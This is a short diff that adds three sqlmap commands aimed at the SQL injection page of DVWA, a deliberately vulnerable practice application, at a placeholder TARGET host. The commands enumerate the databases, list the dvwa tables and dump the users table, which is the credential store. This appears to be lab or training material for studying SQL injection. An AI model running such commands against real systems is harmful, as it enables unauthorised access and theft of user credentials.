@@ -1,0 +1,3 @@
+sqlmap -u "http://TARGET/dvwa/vulnerabilities/sqli/?id=1" --cookie="PHPSESSID=xxx; security=low" --dbs
+sqlmap -u "http://TARGET/dvwa/vulnerabilities/sqli/?id=1" --cookie="PHPSESSID=xxx; security=low" -D dvwa --tables
+sqlmap -u "http://TARGET/dvwa/vulnerabilities/sqli/?id=1" --cookie="PHPSESSID=xxx; security=low" -D dvwa -T users --dump
